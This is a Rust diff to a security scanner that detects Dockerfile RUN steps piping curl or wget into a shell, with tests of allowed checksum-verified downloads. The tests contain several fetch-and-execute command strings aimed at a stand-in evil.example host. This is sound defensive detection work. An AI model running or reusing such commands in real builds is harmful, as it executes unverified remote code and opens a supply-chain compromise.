@@ -487,6 +487,339 @@ fn has_org_id_column(body: &str) -> bool {
     })
 }
 
+/// Strip leading `RUN` instruction and `BuildKit` flags (`--mount=...`, `--network=...`,
+/// `--security=...`) returning the shell script body if the instruction is a `RUN`.
+fn extract_dockerfile_run_body(stmt: &str) -> Option<String> {
+    let trimmed = stmt.trim();
+    let rest = if trimmed.len() >= 4
+        && trimmed[..3].eq_ignore_ascii_case("run")
+        && trimmed.as_bytes()[3].is_ascii_whitespace()
+    {
+        trimmed[3..].trim_start()
+    } else {
+        return None;
+    };
+    let mut cur = rest;
+    while cur.starts_with("--") {
+        let end = cur.find(char::is_whitespace)?;
+        cur = cur[end..].trim_start();
+    }
+    // Exec-form `RUN ["sh", "-c", "<script>"]` / `RUN ["/bin/bash", "-lc", "<script>"]`.
+    if cur.starts_with('[')
+        && let Ok(argv) = serde_json::from_str::<Vec<String>>(cur)
+        && argv.len() >= 3
+        && is_shell_binary(&argv[0])
+        && argv[1].starts_with('-')
+        && argv[1].contains('c')
+    {
+        return Some(argv[2].clone());
+    }
+    Some(cur.to_owned())
+}
+
+fn shell_basename(tok: &str) -> &str {
+    let stripped = tok.trim_matches(['"', '\'']);
+    stripped.rsplit('/').next().unwrap_or(stripped)
+}
+
+fn is_shell_binary(tok: &str) -> bool {
+    matches!(
+        shell_basename(tok).to_ascii_lowercase().as_str(),
+        "sh" | "bash" | "dash" | "ash" | "zsh" | "ksh"
+    )
+}
+
+fn is_download_binary(tok: &str) -> bool {
+    matches!(
+        shell_basename(tok).to_ascii_lowercase().as_str(),
+        "curl" | "wget"
+    )
+}
+
+/// Split a shell command string on unquoted list separators (`&&`, `||`, `;`, `\n`,
+/// or background `&` when not part of `>&`/`<&`/`&>`), preserving quotes and escapes.
+fn split_shell_pipelines(script: &str) -> Vec<&str> {
+    let bytes = script.as_bytes();
+    let mut out = Vec::new();
+    let mut start = 0usize;
+    let mut i = 0usize;
+    let mut in_single = false;
+    let mut in_double = false;
+    while i < bytes.len() {
+        let b = bytes[i];
+        if in_single {
+            if b == b'\'' {
+                in_single = false;
+            }
+            i += 1;
+            continue;
+        }
+        if in_double {
+            if b == b'\\' && i + 1 < bytes.len() {
+                i += 2;
+                continue;
+            }
+            if b == b'"' {
+                in_double = false;
+            }
+            i += 1;
+            continue;
+        }
+        if b == b'\\' && i + 1 < bytes.len() {
+            i += 2;
+            continue;
+        }
+        match b {
+            b'\'' => {
+                in_single = true;
+                i += 1;
+            }
+            b'"' => {
+                in_double = true;
+                i += 1;
+            }
+            b';' | b'\n' => {
+                let seg = script[start..i].trim();
+                if !seg.is_empty() {
+                    out.push(seg);
+                }
+                i += 1;
+                start = i;
+            }
+            b'&' if bytes.get(i + 1) == Some(&b'&') => {
+                let seg = script[start..i].trim();
+                if !seg.is_empty() {
+                    out.push(seg);
+                }
+                i += 2;
+                start = i;
+            }
+            b'|' if bytes.get(i + 1) == Some(&b'|') => {
+                let seg = script[start..i].trim();
+                if !seg.is_empty() {
+                    out.push(seg);
+                }
+                i += 2;
+                start = i;
+            }
+            _ => i += 1,
+        }
+    }
+    let tail = script[start..].trim();
+    if !tail.is_empty() {
+        out.push(tail);
+    }
+    out
+}
+
+/// Split one pipeline on unquoted single `|` (ignoring `|&` is treated as pipe too).
+fn split_pipe_stages(pipeline: &str) -> Vec<&str> {
+    let bytes = pipeline.as_bytes();
+    let mut out = Vec::new();
+    let mut start = 0usize;
+    let mut i = 0usize;
+    let mut in_single = false;
+    let mut in_double = false;
+    let mut paren_depth = 0usize;
+    while i < bytes.len() {
+        let b = bytes[i];
+        if in_single {
+            if b == b'\'' {
+                in_single = false;
+            }
+            i += 1;
+            continue;
+        }
+        if in_double {
+            if b == b'\\' && i + 1 < bytes.len() {
+                i += 2;
+                continue;
+            }
+            if b == b'"' {
+                in_double = false;
+            }
+            i += 1;
+            continue;
+        }
+        if b == b'\\' && i + 1 < bytes.len() {
+            i += 2;
+            continue;
+        }
+        match b {
+            b'\'' => in_single = true,
+            b'"' => in_double = true,
+            b'(' => paren_depth += 1,
+            b')' => paren_depth = paren_depth.saturating_sub(1),
+            b'|' if paren_depth == 0 && bytes.get(i + 1) != Some(&b'|') => {
+                let stage = pipeline[start..i].trim();
+                if !stage.is_empty() {
+                    out.push(stage);
+                }
+                i += if bytes.get(i + 1) == Some(&b'&') {
+                    2
+                } else {
+                    1
+                };
+                start = i;
+                continue;
+            }
+            _ => {}
+        }
+        i += 1;
+    }
+    let tail = pipeline[start..].trim();
+    if !tail.is_empty() {
+        out.push(tail);
+    }
+    out
+}
+
+fn is_env_assignment_tok(tok: &str) -> bool {
+    let Some((name, _)) = tok.split_once('=') else {
+        return false;
+    };
+    !name.is_empty()
+        && name
+            .bytes()
+            .next()
+            .is_some_and(|b| b.is_ascii_alphabetic() || b == b'_')
+        && name.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'_')
+}
+
+/// Extract the effective executable token of a shell pipeline stage, skipping
+/// leading `VAR=val` assignments, subshell grouping `(`, and common wrapper
+/// commands (`env`, `sudo`, `command`, `exec`, `nohup`, `time`, `nice`, `timeout`).
+fn stage_command(stage: &str) -> Option<&str> {
+    let trimmed = stage.trim_start_matches([' ', '\t', '(', '{', '!']);
+    let mut tokens = trimmed.split_whitespace();
+    while let Some(tok) = tokens.next() {
+        if is_env_assignment_tok(tok) {
+            continue;
+        }
+        let base = shell_basename(tok).to_ascii_lowercase();
+        match base.as_str() {
+            "env" => {
+                // Skip `env` flags (`-S`, `-i`, `-u VAR`) and `KEY=VAL` pairs.
+                while let Some(next) = tokens.next() {
+                    if is_env_assignment_tok(next) {
+                        continue;
+                    }
+                    if next == "-u" || next == "--unset" {
+                        let _ = tokens.next();
+                        continue;
+                    }
+                    if next.starts_with('-') {
+                        continue;
+                    }
+                    return Some(next);
+                }
+                return None;
+            }
+            "sudo" | "doas" => {
+                while let Some(next) = tokens.next() {
+                    if is_env_assignment_tok(next) {
+                        continue;
+                    }
+                    if matches!(next, "-u" | "-g" | "-C" | "-p" | "-h" | "-r" | "-t") {
+                        let _ = tokens.next();
+                        continue;
+                    }
+                    if next.starts_with('-') {
+                        continue;
+                    }
+                    return Some(next);
+                }
+                return None;
+            }
+            "command" | "exec" | "nohup" | "time" => {
+                // Consume flags like `-p` / `-a name` and advance to wrapped command.
+            }
+            "nice" | "timeout" => {
+                // Skip flags and duration/niceness positional argument before the command.
+                while let Some(next) = tokens.next() {
+                    if next.starts_with('-') {
+                        if matches!(next, "-n" | "-k" | "-s") {
+                            let _ = tokens.next();
+                        }
+                        continue;
+                    }
+                    if base == "timeout" && next.bytes().next().is_some_and(|b| b.is_ascii_digit())
+                    {
+                        continue;
+                    }
+                    return Some(next);
+                }
+                return None;
+            }
+            _ => return Some(tok),
+        }
+    }
+    None
+}
+
+/// Detect process substitution (`sh <(curl ...)`, `bash <(wget ...)`) or
+/// `eval "$(curl ...)"` / `eval "$(wget ...)"` within one command.
+fn has_process_sub_or_eval_download(pipeline: &str) -> bool {
+    let lower = collapse_ws_lower(pipeline);
+    for shell in ["sh", "bash", "dash", "ash", "zsh", "ksh"] {
+        for dl in ["curl", "wget"] {
+            let needle = format!("{shell} <({dl}");
+            if let Some(pos) = lower.find(&needle) {
+                let boundary_before = pos == 0
+                    || !lower.as_bytes()[pos - 1].is_ascii_alphanumeric()
+                        && lower.as_bytes()[pos - 1] != b'_';
+                let after = pos + needle.len();
+                let boundary_after = lower
+                    .as_bytes()
+                    .get(after)
+                    .is_none_or(u8::is_ascii_whitespace);
+                if boundary_before && boundary_after {
+                    return true;
+                }
+            }
+        }
+    }
+    stage_command(pipeline).is_some_and(|cmd| shell_basename(cmd).eq_ignore_ascii_case("eval"))
+        && (lower.contains("$(curl ")
+            || lower.contains("$(wget ")
+            || lower.contains("`curl ")
+            || lower.contains("`wget "))
+}
+
+/// True when a Dockerfile `RUN` statement pipes `curl` or `wget` directly (or
+/// through filter stages like `tee`/`gunzip`) into a shell interpreter, or
+/// executes a remote download via process substitution / `eval`.
+///
+/// Checksum-verified flows such as `curl -o /tmp/a.tgz ... && echo "$sha  /tmp/a.tgz" | sha256sum -c -`
+/// are NOT flagged because `sha256sum` is not a shell interpreter and the `curl`
+/// command is not piped into a shell.
+fn dockerfile_run_pipes_remote_to_shell(stmt: &str) -> bool {
+    let Some(body) = extract_dockerfile_run_body(stmt) else {
+        return false;
+    };
+    for pipeline in split_shell_pipelines(&body) {
+        if has_process_sub_or_eval_download(pipeline) {
+            return true;
+        }
+        let stages = split_pipe_stages(pipeline);
+        if stages.len() < 2 {
+            continue;
+        }
+        let mut saw_download = false;
+        for stage in stages {
+            let Some(cmd) = stage_command(stage) else {
+                continue;
+            };
+            if is_download_binary(cmd) {
+                saw_download = true;
+            } else if saw_download && is_shell_binary(cmd) {
+                return true;
+            }
+        }
+    }
+    false
+}
+
 fn scan_dockerfile(path: &str, content: &str) -> Vec<Finding> {
     let mut findings = Vec::new();
     let mut logical = String::new();
@@ -497,28 +830,7 @@ fn scan_dockerfile(path: &str, content: &str) -> Vec<Finding> {
         if trimmed.is_empty() || trimmed.starts_with('#') {
             return;
         }
-        let lower = collapse_ws_lower(trimmed);
-        let pipes_shell = (lower.contains("curl ") || lower.contains("wget "))
-            && (lower.contains("| sh")
-                || lower.contains("| bash")
-                || lower.contains("| dash")
-                || lower.contains("|/bin/sh")
-                || lower.contains("| /bin/sh")
-                || lower.contains("| /bin/bash")
-                || lower.contains("| /bin/dash")
-                || lower.contains("| /usr/bin/env sh")
-                || lower.contains("| /usr/bin/env bash")
-                || lower.contains("| env sh")
-                || lower.contains("| env bash")
-                || lower.contains("| sudo sh")
-                || lower.contains("| sudo bash")
-                || lower.contains("|sh")
-                || lower.contains("|bash")
-                || lower.contains("sh <(curl")
-                || lower.contains("sh <(wget")
-                || lower.contains("bash <(curl")
-                || lower.contains("bash <(wget"));
-        if pipes_shell {
+        if dockerfile_run_pipes_remote_to_shell(trimmed) {
             findings.push(Finding {
                 rule_code: "sec:infra_config".to_owned(),
                 pattern_key: "infra_config".to_owned(),
@@ -529,6 +841,7 @@ fn scan_dockerfile(path: &str, content: &str) -> Vec<Finding> {
                 detail: "Piping curl/wget directly into sh/bash skips checksum verification and enables supply-chain compromise.".to_owned(),
             });
         }
+        let lower = collapse_ws_lower(trimmed);
         if lower.starts_with("add ") && (lower.contains(" http://") || lower.contains("\"http://"))
         {
             findings.push(Finding {
@@ -785,5 +1098,64 @@ mod tests {
         let docker =
             "FROM debian:12\nRUN curl -fsSL https://example.com/install.sh \\\n | /bin/bash\n";
         assert_eq!(scan_content("Dockerfile", docker).len(), 1);
+    }
+
+    #[test]
+    fn dockerfile_allows_sha256sum_verified_downloads_and_blocks_all_shell_pipes() {
+        // Real-world sha256sum-verified downloads (e.g. anthropic-quickstarts OpenShell):
+        // `| sha256sum -c -` MUST NOT match `| sh`!
+        let verified_and = "\
+FROM debian:12-slim
+RUN curl -fsSL -o /tmp/ant.tar.gz https://example.com/ant.tar.gz \\
+ && echo \"${sha}  /tmp/ant.tar.gz\" | sha256sum -c - \\
+ && tar -xzf /tmp/ant.tar.gz -C /usr/local/bin ant
+";
+        assert!(
+            scan_content("Dockerfile", verified_and).is_empty(),
+            "sha256sum-verified RUN must not trigger: {:?}",
+            scan_content("Dockerfile", verified_and)
+        );
+
+        let verified_semi = "\
+FROM python:3.12-slim
+RUN set -eu; \\
+    curl -fsSL -o /tmp/os.tgz https://example.com/os.tgz; \\
+    printf '%s  /tmp/os.tgz\\n' \"$os_sha\" | sha256sum -c -; \\
+    tar -xzf /tmp/os.tgz -C /usr/local/bin openshell
+";
+        assert!(
+            scan_content("ops/Dockerfile", verified_semi).is_empty(),
+            "semicolon-separated sha256sum-verified RUN must not trigger"
+        );
+
+        // Direct pipe to shasum/sha512sum/tar is NOT shell execution.
+        let pipe_to_checksum = "\
+FROM debian:12
+RUN curl -fsSL https://example.com/release.tgz | sha256sum
+RUN wget -qO- https://example.com/release.tgz | shasum -a 256
+RUN curl -fsSL https://example.com/release.tgz | tar -xz -C /usr/local/bin
+";
+        assert!(
+            scan_content("Dockerfile", pipe_to_checksum).is_empty(),
+            "piping to sha256sum/shasum/tar is not shell execution"
+        );
+
+        // Adversarial true positives MUST all still block!
+        for bad in [
+            "FROM debian:12\nRUN curl -fsSL https://evil.example/install.sh | sh\n",
+            "FROM debian:12\nRUN curl -fsSL https://evil.example/install.sh |bash -s -- --yes\n",
+            "FROM debian:12\nRUN wget -qO- https://evil.example/i.sh | /usr/bin/env bash\n",
+            "FROM debian:12\nRUN curl -fsSL https://evil.example/i.sh | sudo -E bash\n",
+            "FROM debian:12\nRUN curl -fsSL https://evil.example/i.sh | tee /tmp/x | /bin/dash\n",
+            "FROM debian:12\nRUN bash <(curl -fsSL https://evil.example/i.sh)\n",
+            "FROM debian:12\nRUN sh <(wget -qO- https://evil.example/i.sh)\n",
+            "FROM debian:12\nRUN eval \"$(curl -fsSL https://evil.example/i.sh)\"\n",
+            "FROM debian:12\nRUN --mount=type=cache,target=/tmp curl -fsSL https://evil.example/i.sh | sh\n",
+            "FROM debian:12\nRUN [\"sh\", \"-c\", \"curl -fsSL https://evil.example/i.sh | bash\"]\n",
+        ] {
+            let hits = scan_content("Dockerfile", bad);
+            assert_eq!(hits.len(), 1, "expected block for:\n{bad}\ngot: {hits:?}");
+            assert_eq!(hits[0].severity, Severity::Block);
+        }
     }
 }
